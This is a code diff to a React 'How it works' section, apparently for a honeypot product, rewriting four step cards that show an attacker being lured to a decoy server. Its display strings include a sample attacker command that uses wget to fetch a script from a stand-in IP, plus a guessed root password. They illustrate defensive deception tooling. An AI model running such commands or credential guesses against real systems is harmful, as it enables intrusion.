@@ -8,24 +8,24 @@ import { sceneState } from "./scene/scene-state";
 
 const STEPS = [
   {
-    title: "Detect",
-    body: "Network, IDS, and host telemetry is correlated against MITRE ATT&CK. In the current release this pipeline is simulated end to end so you can evaluate the workflow.",
-    meta: "web-cluster-1  ·  T1110 brute force  ·  confidence 91%",
+    title: "Lure",
+    body: "A sensor looks like an ordinary server with SSH and a web login. Nobody has a reason to connect to it, so every visit is worth your attention.",
+    meta: "web-01  ·  ssh 22  ·  http 80",
   },
   {
-    title: "Redirect",
-    body: "The attacker's session is steered away from production into a decoy that looks like the targeted host. The kernel-level redirect is the planned mechanism; today the dashboard shows it as a simulation.",
-    meta: "sock_redirect  ·  10.0.4.12 → honey-web-01  ·  0 packets lost",
+    title: "Connect",
+    body: "Someone scanning the network finds the decoy and starts guessing passwords. They spend their time there instead of on a server that matters.",
+    meta: "203.0.113.7  ·  root / 123456  ·  login failed",
   },
   {
     title: "Deceive",
-    body: "A twin of the targeted host is stood up and seeded with believable data and planted credentials, so the attacker keeps working while production stays untouched.",
-    meta: "honey-web-01  ·  4 vCPU  ·  planted: ~/.aws/credentials",
+    body: "A guess works, and they get a shell on a machine that does not exist. The files and commands look real. Nothing they type runs on your host.",
+    meta: "root@web-01:~#  wget http://203.0.113.7/x.sh",
   },
   {
-    title: "Extract",
-    body: "Every command, payload, and exfil attempt is recorded. IOCs and TTPs land in the profile before the attacker notices.",
-    meta: "3 IOCs  ·  T1552.001  ·  185.220.101.3",
+    title: "Report",
+    body: "Logins, commands and downloads reach your dashboard within seconds, matched to MITRE ATT&CK techniques with the indicators ready to copy.",
+    meta: "T1105 ingress tool transfer  ·  2 indicators  ·  alert sent",
   },
 ];
 
@@ -122,10 +122,10 @@ export function HowItWorks() {
             id="how-title"
             className="text-display text-[clamp(1.75rem,3.2vw,2.5rem)] leading-[1.1] font-semibold tracking-[-0.015em] text-ink"
           >
-            How a breach becomes intelligence
+            What happens when someone connects
           </h2>
           <p className="mt-4 max-w-[46ch] text-base text-ink-muted">
-            Four stages, each automated. An operator can watch every one of them from the command center.
+            The attacker sees a server. You see everything they do on it.
           </p>
 
           {pinned ? (
